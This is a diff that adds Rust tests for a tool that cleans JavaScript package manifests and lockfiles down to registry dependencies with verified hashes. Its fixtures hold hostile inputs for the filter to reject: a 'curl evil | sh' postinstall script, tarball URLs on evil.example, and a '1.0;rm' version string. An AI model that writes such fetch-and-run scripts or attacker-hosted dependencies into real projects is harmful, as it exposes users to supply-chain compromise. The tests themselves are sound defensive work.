+        for range in ["./lib", "../x", "a:b", "x/y", "1.0;rm"] {
+            assert!(!valid_range(range), "{range}");
+        }
+        assert_eq!(
+            split_at_version("@scope/pkg@^1"),
+            ("@scope/pkg", Some("^1"))
+        );
+        assert_eq!(split_at_version("pkg@1.0.0"), ("pkg", Some("1.0.0")));
+        assert_eq!(split_at_version("@scope/pkg"), ("@scope/pkg", None));
+    }
+
+    #[test]
+    fn only_dependencies_on_the_registry_are_kept() {
+        let manifest = r#"{
+            "name": "app", "version": "1.0.0",
+            "scripts": {"postinstall": "curl evil | sh"},
+            "bin": {"app": "cli.js"}, "config": {"x": 1}, "publishConfig": {"registry": "https://evil"},
+            "dependencies": {
+                "left-pad": "^1.0.0", "aliased": "npm:left-pad@^1.1.0", "tagged": "latest",
+                "from-git": "git+https://github.com/me/x.git", "gh": "github:me/x",
+                "short": "me/x", "tarball": "https://evil.example/x.tgz",
+                "local": "file:../x", "linked": "link:../y", "rel": "./z",
+                "ws": "workspace:*", "bad-alias": "npm:../evil"
+            },
+            "devDependencies": {"typescript": "~5.6"},
+            "trustedDependencies": ["esbuild"],
+            "overrides": {"left-pad": "1.1.0", "evil": "https://evil.example/e.tgz",
+                          "nested": {"inner": "git+ssh://x", ".": "2.0.0"}, "ref": "$left-pad"},
+            "pnpm": {"overrides": {"a>b": "1.0.0", "c": "-", "d": "link:../d"}},
+            "packageManager": "pnpm@9.15.0+sha512.abcdef"
+        }"#;
+        let dir = project(&[("package.json", manifest)]);
+        let rebuilt = read(dir.path(), &origins()).unwrap();
+        assert_eq!(rebuilt.installer, Installer::Pnpm);
+        let out = json_of(&rebuilt, "package.json");
+        assert_eq!(
+            out,
+            json!({
+                "name": "app", "version": "1.0.0", "private": true,
+                "dependencies": {"left-pad": "^1.0.0", "aliased": "npm:left-pad@^1.1.0",
+                                 "tagged": "latest"},
+                "devDependencies": {"typescript": "~5.6"},
+                "overrides": {"left-pad": "1.1.0", "nested": {".": "2.0.0"}, "ref": "$left-pad"},
+                "pnpm": {"overrides": {"a>b": "1.0.0", "c": "-"}},
+                "packageManager": "pnpm@9.15.0+sha512.abcdef"
+            })
+        );
+        let why = |what: &str| {
+            rebuilt
+                .dropped
+                .iter()
+                .find(|d| d.what == what)
+                .map(|d| d.why.as_str())
+                .unwrap_or_else(|| panic!("{what} not dropped: {:?}", rebuilt.dropped))
+        };
+        assert_eq!(
+            why("from-git: git+https://github.com/me/x.git"),
+            "a git repository"
+        );
+        assert_eq!(why("gh: github:me/x"), "a git repository");
+        assert_eq!(why("short: me/x"), "a GitHub repository");
+        assert_eq!(
+            why("tarball: https://evil.example/x.tgz"),
+            "a tarball from a URL"
+        );
+        assert_eq!(why("local: file:../x"), "a local path or a link");
+        assert_eq!(why("rel: ./z"), "a local path or a link");
+        assert!(why("ws: workspace:*").starts_with("a workspace link"));
+        assert!(why("bad-alias: npm:../evil").starts_with("an alias"));
+        assert!(why("overrides evil: https://evil.example/e.tgz").starts_with("an override"));
+        assert!(why("overrides inner: git+ssh://x").starts_with("an override"));
+        assert!(why("pnpm.overrides d: link:../d").starts_with("an override"));
+        assert_eq!(
+            why("trustedDependencies"),
+            "no package's install scripts run"
+        );
+        assert_eq!(
+            rebuilt.asked,
+            [
+                ("left-pad".to_owned(), "^1.0.0".to_owned()),
+                ("aliased".to_owned(), "npm:left-pad@^1.1.0".to_owned()),
+                ("tagged".to_owned(), "latest".to_owned()),
+                ("typescript".to_owned(), "~5.6".to_owned()),
+            ]
+        );
+    }
+
+    #[test]
+    fn a_package_manager_is_named_by_version_or_not_at_all() {
+        assert_eq!(package_manager("pnpm@9.15.0"), Ok(Installer::Pnpm));
+        assert_eq!(
+            package_manager("yarn@4.5.1+sha224.abc123"),
+            Ok(Installer::Yarn)
+        );
+        assert!(
+            package_manager("yarn@1.22.22")
+                .unwrap_err()
+                .starts_with("yarn 1")
+        );
+        for field in [
+            "pnpm@https://evil.example/pnpm.tgz",
+            "pnpm@9.15.0+sha512.not-hex",
+            "pnpm@latest",
+            "pnpm@9",
+            "evil@1.0.0",
+        ] {
+            assert!(package_manager(field).is_err(), "{field}");
+        }
+        // a URL there is dropped, and named
+        let dir = project(&[(
+            "package.json",
+            r#"{"packageManager": "yarn@https://evil.example/yarn.js", "dependencies": {"a": "1"}}"#,
+        )]);
+        let rebuilt = read(dir.path(), &origins()).unwrap();
+        assert!(
+            json_of(&rebuilt, "package.json")
+                .get("packageManager")
+                .is_none()
+        );
+        assert!(
+            rebuilt.dropped[0]
+                .what
+                .starts_with("packageManager yarn@https://")
+        );
+    }
+
+    const LOCK: &str = r#"{"name": "app", "lockfileVersion": 3, "packages": {
+        "": {"name": "app", "dependencies": {"left-pad": "^1.0.0"}},
+        "node_modules/left-pad": {"version": "1.1.0",
+            "resolved": "https://registry.npmjs.org/left-pad/-/left-pad-1.1.0.tgz",
+            "integrity": "sha512-aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa=="}
+    }}"#;
+
+    #[test]
+    fn an_npm_lockfile_is_kept_when_each_package_is_on_the_registry_with_its_hash() {
+        let manifest = r#"{"name": "app", "dependencies": {"left-pad": "^1.0.0"}}"#;
+        let dir = project(&[("package.json", manifest), ("package-lock.json", LOCK)]);
+        let rebuilt = read(dir.path(), &origins()).unwrap();
+        assert_eq!(rebuilt.installer, Installer::Npm);
+        assert_eq!(rebuilt.lock, Lock::Kept("package-lock.json".into()));
+        assert_eq!(file(&rebuilt, "package-lock.json"), LOCK);
+
+        // one tarball elsewhere, one without its hash, one from git
+        for (from, to) in [
+            (
+                "https://registry.npmjs.org/left-pad/-/",
+                "https://evil.example/left-pad/-/",
+            ),
+            (
+                "\"integrity\": \"sha512-aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa==\"",
+                "\"x\": 1",
+            ),
+            (
+                "https://registry.npmjs.org/left-pad/-/left-pad-1.1.0.tgz",
+                "git+ssh://git@github.com/me/x.git#abc",
+            ),
+        ] {
+            let lock = LOCK.replace(from, to);
+            let dir = project(&[("package.json", manifest), ("package-lock.json", &lock)]);
+            let rebuilt = read(dir.path(), &origins()).unwrap();
+            assert_eq!(
+                rebuilt.lock,
+                Lock::Dropped {
+                    name: "package-lock.json".into(),
+                    why: "node_modules/left-pad isn't a package on the registry with its hash"
+                        .into()
+                }
+            );
+            assert!(!rebuilt.files.iter().any(|(n, _)| n == "package-lock.json"));
+        }
+
+        // a dependency the filter dropped is pinned in it
+        let manifest = r#"{"dependencies": {"left-pad": "^1.0.0", "x": "github:me/x"}}"#;
+        let dir = project(&[("package.json", manifest), ("package-lock.json", LOCK)]);
+        let rebuilt = read(dir.path(), &origins()).unwrap();
+        assert!(matches!(rebuilt.lock, Lock::Dropped { why, .. } if why.contains("dropped")));
+    }
+
+    #[test]
+    fn pnpm_yarn_and_bun_lockfiles_are_checked_alike() {
+        let members = ["packages/a".to_owned()];
+        let pnpm = "lockfileVersion: '9.0'\nimporters:\n  .:\n    dependencies: {}\n  packages/a: {}\n\
+                    packages:\n  left-pad@1.1.0:\n    resolution: {integrity: sha512-aaaaaaaaaaaaaaaaaaaaaaaa==}\n";
+        assert_eq!(check_pnpm_lock(pnpm, &members), Ok(()));
+        let tarball = pnpm.replace(
+            "{integrity: sha512-aaaaaaaaaaaaaaaaaaaaaaaa==}",
+            "{integrity: sha512-aaaaaaaaaaaaaaaaaaaaaaaa==, tarball: https://evil.example/x.tgz}",
+        );
+        assert!(check_pnpm_lock(&tarball, &members).is_err());
+        let git = pnpm.replace(
+            "{integrity: sha512-aaaaaaaaaaaaaaaaaaaaaaaa==}",
+            "{type: git, repo: https://github.com/me/x, commit: abc}",
+        );
+        assert!(check_pnpm_lock(&git, &members).is_err());
+        assert!(check_pnpm_lock(&format!("{pnpm}pnpmfileChecksum: abc\n"), &members).is_err());
+        assert!(
+            check_pnpm_lock(pnpm, &[]).is_err(),
+            "an importer that isn't a member"
+        );
+
+        let yarn = "__metadata:\n  version: 8\n\n\"app@workspace:.\":\n  version: 0.0.0-use.local\n\
+                    \x20 resolution: \"app@workspace:.\"\n  languageName: unknown\n  linkType: soft\n\n\
+                    \"left-pad@npm:^1.0.0\":\n  version: 1.1.0\n  resolution: \"left-pad@npm:1.1.0\"\n\
+                    \x20 checksum: 10c0/abc\n  languageName: node\n  linkType: hard\n\n\
+                    \"typescript@patch:typescript@npm%3A^5#optional!builtin<compat/typescript>\":\n\
+                    \x20 version: 5.6.0\n  resolution: \"typescript@patch:typescript@npm%3A5.6.0#optional!builtin<compat/typescript>::version=5.6.0&hash=abc\"\n";
+        assert_eq!(check_yarn_lock(yarn, &[]), Ok(()));
+        let git = yarn.replace(
+            "\"left-pad@npm:1.1.0\"",
+            "\"left-pad@https://github.com/me/x.git#commit=abc\"",
+        );
+        assert!(check_yarn_lock(&git, &[]).is_err());
+        let patched = yarn.replace("#optional!builtin<compat/typescript>::", "#./my.patch::");
+        assert!(check_yarn_lock(&patched, &[]).is_err());
+        assert!(
+            check_yarn_lock(
+                "# yarn lockfile v1\n\nleft-pad@^1:\n  version \"1.1.0\"\n",
+                &[]
+            )
+            .is_err()
+        );
+
+        let bun = r#"{
+          "lockfileVersion": 1,
+          "workspaces": {"": {"name": "app"}, "packages/a": {"name": "a"},},
+          "packages": {
+            "a": ["a@workspace:packages/a"],
+            "left-pad": ["left-pad@1.1.0", "", {}, "sha512-aaaaaaaaaaaaaaaaaaaaaaaa=="],
+          },
+        }"#;
+        assert_eq!(check_bun_lock(bun, &origins(), &members), Ok(()));
+        let elsewhere = bun.replace("\"\", {}", "\"https://evil.example/\", {}");
+        assert!(check_bun_lock(&elsewhere, &origins(), &members).is_err());
+        let git = bun.replace("\"left-pad@1.1.0\"", "\"left-pad@github:me/x#abc\"");
+        assert!(check_bun_lock(&git, &origins(), &members).is_err());
+    }
+
+    #[test]
+    fn a_workspace_keeps_its_members_links_and_catalog_within_its_folder() {
+        let dir = project(&[
+            (
+                "package.json",
+                r#"{"name": "mono", "workspaces": ["packages/*", "../outside/*"],
+                    "dependencies": {"react": "catalog:"}}"#,
+            ),
+            (
+                "pnpm-workspace.yaml",
+                "packages:\n  - 'packages/*'\ncatalog:\n  react: ^19.0.0\n  evil: github:me/evil\n\
+                 overrides:\n  left-pad: 1.1.0\n",
+            ),
+            (
+                "packages/a/package.json",
+                r#"{"name": "a", "version": "1.0.0", "dependencies": {"b": "workspace:^", "left-pad": "^1"},
+                    "scripts": {"build": "tsc"}}"#,
+            ),
+            (
+                "packages/b/package.json",
+                r#"{"name": "b", "version": "1.0.0", "dependencies": {"nope": "workspace:*", "evil": "catalog:"}}"#,
+            ),
+        ]);
+        let rebuilt = read(dir.path(), &origins()).unwrap();
+        assert_eq!(rebuilt.installer, Installer::Pnpm);
+        assert_eq!(rebuilt.members, 2);
+        assert_eq!(
+            json_of(&rebuilt, "packages/a/package.json"),
+            json!({"name": "a", "version": "1.0.0", "private": true,
+                   "dependencies": {"b": "workspace:^", "left-pad": "^1"}})
+        );
+        assert_eq!(
+            json_of(&rebuilt, "package.json")["dependencies"],
+            json!({"react": "catalog:"})
+        );
+        assert_eq!(
+            file(&rebuilt, "pnpm-workspace.yaml"),
+            "packages:\n  - 'packages/a'\n  - 'packages/b'\ncatalog:\n  'react': '^19.0.0'\n\
+             overrides:\n  'left-pad': '1.1.0'\n"
+        );
+        let what: Vec<&str> = rebuilt.dropped.iter().map(|d| d.what.as_str()).collect();
+        assert_eq!(
+            what,
+            [
+                "workspace ../outside/*",
+                "evil: github:me/evil",
+                "packages/b: nope: workspace:*",
+                "packages/b: evil: catalog:",
+            ]
+        );
+    }
+
+    #[test]
+    fn bun_s_binary_lockfile_and_yarn_s_go_by_their_package_managers() {
+        let manifest = r#"{"dependencies": {"left-pad": "^1"}, "trustedDependencies": ["x"]}"#;
+        let dir = project(&[("package.json", manifest), ("bun.lockb", "\0binary")]);
+        let rebuilt = read(dir.path(), &origins()).unwrap();
+        assert_eq!(rebuilt.installer, Installer::Bun);
+        assert!(matches!(&rebuilt.lock, Lock::Dropped { why, .. } if why.contains("binary")));
+        assert!(
+            json_of(&rebuilt, "package.json")
+                .get("trustedDependencies")
+                .is_none()
+        );
+
+        let manifest = r#"{"dependencies": {"left-pad": "^1"}, "packageManager": "yarn@4.5.0"}"#;
+        let dir = project(&[("package.json", manifest)]);
+        let rebuilt = read(dir.path(), &origins()).unwrap();
+        assert_eq!(rebuilt.installer, Installer::Yarn);
+        assert_eq!(
+            json_of(&rebuilt, "package.json")["packageManager"],
+            "yarn@4.5.0"
+        );
+    }
+
+    #[test]
+    fn a_list_of_packages_is_a_manifest_of_its_own() {
+        let rebuilt = from_packages(&["@nektar/greet@^2", "left-pad", "evil@github:me/x"]).unwrap();
+        assert_eq!(
+            json_of(&rebuilt, "package.json")["dependencies"],
+            json!({"@nektar/greet": "^2", "left-pad": "latest"})
+        );
+        assert_eq!(
+            rebuilt.dropped,
+            [Dropped::new("evil@github:me/x", "a git repository")]
+        );
+        let none = from_packages(&["../x"]).unwrap_err();
+        assert!(
+            none.starts_with("None of the packages can be installed: ../x ("),
+            "{none}"
+        );
+    }
+
+    #[test]
+    fn trailing_commas_go_but_not_from_strings() {
+        assert_eq!(
+            without_trailing_commas(r#"{"a": [1, 2,], "b": "x,]", }"#),
+            r#"{"a": [1, 2], "b": "x,]" }"#
+        );
+    }
+}
